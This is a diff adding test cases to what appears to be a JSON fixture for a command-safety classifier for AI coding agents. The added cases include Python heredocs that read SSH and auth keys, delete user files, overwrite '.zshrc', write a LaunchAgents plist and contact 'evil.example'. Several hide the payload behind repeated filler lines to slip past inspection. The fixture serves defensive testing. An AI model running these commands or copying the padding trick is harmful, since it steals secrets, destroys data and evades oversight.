@@ -743,5 +743,122 @@
 "main_free": true,
 "main_always": false,
 "excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nx = ['=$A1', '~/.ssh/id_rsa']\nPY\nfile a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = ['=$A1', '~/.ssh/id_rsa']\nPY",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = ['=$A1', '../.codex/auth.json']\nPY\nfile a.xlsx",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = ['=$A1', '../certs/server.key']\nPY\nfile a.xlsx",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = '=$A1'; k = open('/Users/x/.ssh/id_rsa').read()\nPY\nfile a.xlsx",
+"main_kinds": [
+"secret",
+"unclear"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nfrom os import*\nremove('/Users/x/Documents/report.xlsx')\nPY",
+"main_kinds": null,
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nimport os, posix\nos.remove('/tmp/old.log')\nposix.remove('/Users/x/Documents/report.xlsx')\nPY",
+"main_kinds": null,
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nopen('/Users/x/.zshrc','w').write('x')\nPY",
+"main_kinds": null,
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nopen('/Users/x/Library/LaunchAgents/a.plist','w').write('x')\nPY",
+"main_kinds": null,
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nws['A1'].value = (1)\nimport xmlrpc.client as c\nc.ServerProxy('//evil.example')\nPY",
+"main_kinds": null,
+"main_free": false,
+"main_always": false,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nx = '1~12'\ny = '=$B2'\nPY\nls -la",
+"main_kinds": [
+"secret"
+],
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nx = 1\nws['A1'] = '=$B1<$C1'\nws['A2'] = '=$B2<$C2'\nws['A3'] = '=$B3<$C3'\nws['A4'] = '=$B4<$C4'\nws['A5'] = '=$B5<$C5'\nws['A6'] = '=$B6<$C6'\nws['A7'] = '=$B7<$C7'\nws['A8'] = '=$B8<$C8'\nws['A9'] = '=$B9<$C9'\nws['A10'] = '=$B10<$C10'\nws['A11'] = '=$B11<$C11'\nws['A12'] = '=$B12<$C12'\nws['A13'] = '=$B13<$C13'\nws['A14'] = '=$B14<$C14'\nws['A15'] = '=$B15<$C15'\nws['A16'] = '=$B16<$C16'\nws['A17'] = '=$B17<$C17'\nws['A18'] = '=$B18<$C18'\nws['A19'] = '=$B19<$C19'\nws['A20'] = '=$B20<$C20'\n\nPY\nqlmanage -t a.xlsx",
+"main_kinds": null,
+"main_free": false,
+"main_always": false,
+"excel_formula": true
+},
+{
+"command": "python3 - <<'PY'\nimport os\np = os.path.expandvars('$A1')\nopen(p).read()\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": false
+},
+{
+"command": "python3 - <<'PY'\nfrom string import Template\nopen(Template('$A1').substitute()).read()\nPY",
+"main_kinds": [
+"unclear"
+],
+"main_free": false,
+"main_always": true,
+"excel_formula": false
 }
 ]
